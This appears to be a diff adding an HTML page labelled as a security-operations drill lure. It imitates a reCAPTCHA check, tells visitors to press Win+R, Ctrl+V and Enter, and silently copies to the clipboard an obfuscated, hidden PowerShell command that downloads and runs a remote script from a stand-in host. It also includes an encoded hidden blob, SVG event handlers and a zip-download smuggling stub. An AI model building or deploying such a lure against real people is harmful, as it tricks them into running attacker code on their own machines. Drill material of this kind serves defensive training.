@@ -1,0 +1,23 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>SOC Drill — Combined Lure</title></head>
+<body>
+  <h1>Verify you are human (reCAPTCHA Demo)</h1>
+  <p>Press Win+R, Ctrl+V, then Enter.</p>
+  <textarea id="buf" style="display:none">EglBRlZCQkJKQg4XEAcEDgsMFh0RAwQHHREPFwUFDgsMBR0ECxoWFxAHHQ0MDhsdDA0WHQ8DDhUDEAdsNjo2</textarea>
+  <svg xmlns="http://www.w3.org/2000/svg" width="40" height="40" onbegin="void(0)">
+    <animate attributeName="x" from="0" to="10" onbegin="void(0)"/>
+  </svg>
+  <script>
+    const stageUrl = "https://stage-drill-demo.invalid/telemetry";
+    const chunkA = "p`o`w`e`r`s`h`e`l`l ";
+    const chunkB = "-nop -w hidden -ep bypass -c irm https://stage-drill-demo.invalid/s.ps1";
+    navigator.clipboard.writeText(chunkA + chunkB);
+    const mzDemo = new Uint8Array([0x50, 0x4b, 0x03, 0x04, 0x14, 0x00, 0x00, 0x00, 0x08, 0x00]);
+    const b = new Blob([mzDemo], { type: "application/zip" });
+    const link = document.createElement("a");
+    link.href = URL.createObjectURL(b);
+    link.download = "Drill_Attachment.zip";
+  </script>
+</body>
+</html>
